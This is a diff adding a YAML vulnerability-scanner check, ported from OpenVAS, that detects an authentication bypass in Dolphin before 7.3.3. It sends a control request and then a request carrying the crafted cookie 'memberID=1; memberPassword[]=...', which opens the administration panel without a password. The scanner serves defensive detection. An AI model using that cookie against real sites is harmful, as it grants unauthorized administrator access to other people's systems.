@@ -1,0 +1,97 @@
+# Dolphin administration panel authentication bypass (no CVE)
+#
+# Dolphin before 7.3.3 compares the memberPassword cookie in a way that an array value satisfies, so a request with
+# the cookie memberID=1 and memberPassword[]=<anything> opens the administration panel without the password.
+#
+# Detection (QoD 75, non-intrusive: GET requests only), under the web root and /dolphin:
+#   1. Control: administration/profiles.php without cookies must not show the panel ("Admin Menu" with a Logout link).
+#   2. The same page with the cookie "memberID=1; memberPassword[]=noctis" must show the panel.
+#
+# Ported from OpenVAS/Greenbone NASL 2016/gb_dolphin_auth_bypass_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.106361); improvement: control request without the cookie.
+uid: 2d9e6f31-a4b8-4c57-8e02-b7c15d3a9f60
+name: "Dolphin administration panel authentication bypass"
+description: |
+  Dolphin before 7.3.3 lets a request with the cookie memberID=1 and an array value memberPassword[] open the
+  administration panel without knowing the password.
+
+  The check requests administration/profiles.php under the web root and /dolphin, first without cookies (the page
+  must not show the panel) and then with the crafted cookie, and reports the site when the second answer shows the
+  "Admin Menu" page with a Logout link. Both requests only read.
+cves: []
+severity: high
+category: auth-bypass
+confidence_base: 0.30
+tags: [dolphin, boonex, auth-bypass, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.boonex.com/dolphin"
+  # OpenVAS/Greenbone NASL 2016/gb_dolphin_auth_bypass_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/dolphin"]
+
+  - id: init-byp
+    action: set_var
+    var_name: byp
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/administration/profiles.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: ctl.status >= 200 && ctl.status < 500 && !(stridx(b, "Admin Menu") >= 0 && stridx(b, "title=\"Logout\"") >= 0) }
+    store_as: gt
+
+  - id: bypass
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/administration/profiles.php"
+    condition: "gt.ok"
+    headers:
+      Cookie: "memberID=1; memberPassword[]=noctis"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: byp
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(byp.body) == "string" { byp.body } else { "" };
+      #{ ok: gt.ok && byp.status == 200 && stridx(b, "Admin Menu") >= 0 && stridx(b, "title=\"Logout\"") >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Dolphin administration panel authentication bypass"
+        description: "administration/profiles.php showed the administration panel for the cookie memberID=1 with an array memberPassword, while the request without cookies did not."
+        remediation: "Upgrade Dolphin to 7.3.3 or later."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/administration/profiles.php with the crafted cookie on port {{port}} showed the Admin Menu; without it the panel was not shown"
+      stop: true
